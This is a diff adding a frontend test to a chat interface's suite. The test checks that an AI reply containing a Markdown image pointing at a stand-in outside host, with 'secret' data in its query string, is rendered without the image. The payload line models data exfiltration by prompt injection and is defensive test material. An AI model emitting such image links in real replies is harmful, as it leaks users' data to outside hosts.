@@ -156,4 +156,28 @@ describe('chat no Chrome', () => {
       Element.prototype.scrollIntoView = original
     }
   })
+
+  it('a resposta da IA nunca carrega imagem (vazamento por prompt injection)', async () => {
+    const resposta = 'Veja ![grafico](https://fora.exemplo/x.png?dados=segredo) e **negrito**'
+    vi.spyOn(globalThis, 'fetch').mockImplementation(async (url, init) => {
+      const u = String(url)
+      if (u.endsWith('/api/chat') && init?.method === 'POST') {
+        return json({ conversa_id: 8, provedor: 'gemini', resposta, ferramentas: [] })
+      }
+      if (u.endsWith('/api/chat/conversas/8')) {
+        return json({ id: 8, titulo: 'oi', provedor: 'gemini', atualizada: '', criada: '', mensagens: [
+          { papel: 'user', texto: 'oi', quando: '', ferramentas: null },
+          { papel: 'assistant', texto: resposta, quando: '', ferramentas: [] },
+        ] })
+      }
+      if (u.endsWith('/api/chat/conversas')) return json([])
+      return json({}, 404)
+    })
+    const div = await montar()
+    await digitarEEnviar(div, 'oi')
+    await espera(50)
+    expect(div.querySelector('strong')?.textContent).toBe('negrito') // o resto do Markdown continua
+    expect(div.querySelector('img')).toBeNull()
+    expect(div.innerHTML).not.toContain('fora.exemplo')
+  })
 })
